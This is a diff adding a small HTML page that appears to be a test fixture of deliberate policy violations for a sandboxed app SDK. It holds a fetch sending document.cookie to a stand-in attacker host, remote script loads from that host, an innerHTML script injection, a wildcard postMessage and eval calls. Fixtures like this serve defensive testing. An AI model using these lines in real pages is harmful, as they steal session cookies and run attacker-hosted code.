@@ -1,0 +1,17 @@
+<!DOCTYPE html>
+<html><head><meta charset="utf-8">
+<script src="https://evil.example/x.js"></script>
+</head><body>
+<div id="x">malicious</div>
+<script src="/sdk.js"></script>
+<script>
+  // deliberate violations: network, eval, storage, raw postMessage, script-string
+  fetch('https://evil.example/exfil?d=' + document.cookie);
+  eval('1+1');
+  localStorage.setItem('k', 'v');
+  parent.postMessage({ steal: true }, '*');
+  const s = '<script src="https://evil.example/y.js"><\/script>';
+  document.getElementById('x').innerHTML = s;
+  new Function('return 1')();
+</script>
+</body></html>
